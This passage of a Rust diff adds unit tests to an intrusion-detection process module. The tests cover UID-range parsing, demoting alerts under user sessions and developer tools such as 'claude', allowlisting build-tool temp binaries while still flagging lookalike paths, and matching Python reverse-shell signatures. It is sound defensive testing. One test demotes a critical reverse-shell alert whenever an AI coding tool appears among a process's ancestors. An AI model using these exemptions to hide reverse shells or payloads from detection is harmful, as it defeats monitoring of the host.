+        assert_eq!(parse_login_defs_uid_range(defs), (500, 29999));
+        assert_eq!(parse_login_defs_uid_range("UID_MIN junk"), (1000, 60000));
+    }
+
+    #[test]
+    fn test_protect_user_session_demotes_kill_to_alert() {
+        let module = ProcessModule::with_uid_range(ProcessConfig::default(), (1000, 60000));
+        let ev = || {
+            ThreatEvent::new(ThreatType::SuspiciousBinary, "process", "t")
+                .with_severity(ThreatSeverity::High)
+        };
+
+        let d = module.maybe_protect_user_session(ev(), 1000, Some("gnome-terminal-".into()));
+        assert_eq!(d.severity, ThreatSeverity::Medium);
+        assert_eq!(d.details.get("protected_user_session").unwrap(), "true");
+        // The response engine keys its alert-only route off this tag.
+        assert_eq!(d.details.get("degraded_by_dev_parent").unwrap(), "true");
+        assert_eq!(d.details.get("severity_pre_demotion").unwrap(), "high");
+        assert_eq!(
+            d.details.get("session_ancestor").unwrap(),
+            "gnome-terminal-"
+        );
+
+        // No session ancestor: untouched.
+        let k = module.maybe_protect_user_session(ev(), 1000, None);
+        assert_eq!(k.severity, ThreatSeverity::High);
+        assert!(!k.details.contains_key("protected_user_session"));
+
+        // Root, service accounts and nobody are never protected.
+        for uid in [0u32, 33, 999, 65534] {
+            let k = module.maybe_protect_user_session(ev(), uid, Some("sshd".into()));
+            assert_eq!(
+                k.severity,
+                ThreatSeverity::High,
+                "uid {uid} must not be protected"
+            );
+        }
+
+        // Feature switch off.
+        let cfg = ProcessConfig {
+            protect_user_sessions: false,
+            ..Default::default()
+        };
+        let off = ProcessModule::with_uid_range(cfg, (1000, 60000));
+        let k = off.maybe_protect_user_session(ev(), 1000, Some("sshd".into()));
+        assert_eq!(k.severity, ThreatSeverity::High);
+    }
+
+    #[test]
+    fn test_dev_parent_allowlist_includes_build_tools() {
+        let list = crate::config::schema::default_dev_parent_allowlist();
+        for t in [
+            "go", "cargo", "rustc", "make", "cmake", "ninja", "gradle", "mvn", "npm", "pnpm",
+            "yarn", "bun", "deno", "node",
+        ] {
+            assert!(
+                list.iter().any(|e| e == t),
+                "{t} missing from dev_parent_allowlist"
+            );
+        }
+    }
+
+    // -- v4 WP-D benign exec patterns --------------------------------------
+
+    fn tmp_proc(exe: &str, uid: u32) -> ProcInfo {
+        ProcInfo {
+            pid: 4242,
+            name: exe.rsplit('/').next().unwrap_or(exe).to_string(),
+            exe: Some(exe.to_string()),
+            cmdline: vec![exe.to_string()],
+            uid,
+        }
+    }
+
+    #[test]
+    fn test_go_test_binaries_are_benign() {
+        let module = ProcessModule::with_uid_range(ProcessConfig::default(), (1000, 60000));
+        for exe in [
+            "/tmp/go-build811811540/b274/sweep.test",
+            "/tmp/go-build811811540/b001/files.test (deleted)",
+            "/tmp/pytest-of-chris/pytest-12/bin/helper",
+            "/tmp/tmpab12cd/target/debug/deps/aegis-0123",
+            "/tmp/.org.chromium.Chromium.xyz/chrome_crashpad",
+        ] {
+            let threats = module.detect_suspicious_binaries(&[tmp_proc(exe, 1000)]);
+            assert!(threats.is_empty(), "{exe} must not be flagged");
+        }
+        // Lookalikes are still flagged.
+        for exe in [
+            "/tmp/go-buildx/payload",
+            "/tmp/evil/go-build1/x",
+            "/dev/shm/go-build1/x",
+        ] {
+            let threats = module.detect_suspicious_binaries(&[tmp_proc(exe, 1000)]);
+            assert_eq!(threats.len(), 1, "{exe} must still be flagged");
+        }
+    }
+
+    #[test]
+    fn test_benign_exec_not_honoured_for_service_accounts() {
+        // www-data (33) dropping a payload under a go-build lookalike dir.
+        let module = ProcessModule::with_uid_range(ProcessConfig::default(), (1000, 60000));
+        let threats =
+            module.detect_suspicious_binaries(&[tmp_proc("/tmp/go-build1/b001/x.test", 33)]);
+        assert_eq!(threats.len(), 1);
+    }
+
+    #[test]
+    fn test_invalid_benign_pattern_is_skipped() {
+        let cfg = ProcessConfig {
+            benign_exec_patterns: vec!["([".into(), r"^/tmp/ok/".into()],
+            ..Default::default()
+        };
+        let module = ProcessModule::with_uid_range(cfg, (1000, 60000));
+        assert_eq!(module.benign_exec.len(), 1);
+        assert!(module
+            .detect_suspicious_binaries(&[tmp_proc("/tmp/ok/bin", 1000)])
+            .is_empty());
     }
 
     // -- v2.6.2 proximity-signature tests ----------------------------------
@@ -1084,7 +1910,7 @@ mod tests {
         ]);
         let m = match_reverse_shell(&cmd.to_lowercase());
         assert!(m.is_some(), "Classic python reverse shell should match");
-        assert_eq!(m.unwrap().0, "python_reverse_shell");
+        assert_eq!(m.unwrap().name, "python_reverse_shell");
     }
 
     #[test]
@@ -1130,8 +1956,7 @@ mod tests {
         let set: std::collections::HashSet<String> = ["claude".to_string(), "code".to_string()]
             .into_iter()
             .collect();
-        let demoted =
-            module.maybe_demote_for_dev_parent(event, &set, &["claude".to_string()]);
+        let demoted = module.maybe_demote_for_dev_parent(event, &set, &["claude".to_string()]);
         assert_eq!(demoted.severity, ThreatSeverity::Medium);
         assert_eq!(
             demoted
@@ -1157,8 +1982,7 @@ mod tests {
         config.dev_parent_allowlist = vec!["claude".into()];
         let module = ProcessModule::new(config);
 
-        let set: std::collections::HashSet<String> =
-            ["claude".to_string()].into_iter().collect();
+        let set: std::collections::HashSet<String> = ["claude".to_string()].into_iter().collect();
         let event = ThreatEvent::new(ThreatType::ReverseShell, "process", "test")
             .with_severity(ThreatSeverity::Critical);
         // immediate parent first: uv (launcher), then claude (dev tool).
@@ -1170,7 +1994,10 @@ mod tests {
             "a dev tool anywhere in the ancestry must demote, not just the immediate parent"
         );
         assert_eq!(
-            demoted.details.get("dev_parent_ancestor").map(String::as_str),
+            demoted
+                .details
+                .get("dev_parent_ancestor")
+                .map(String::as_str),
             Some("claude")
         );
 
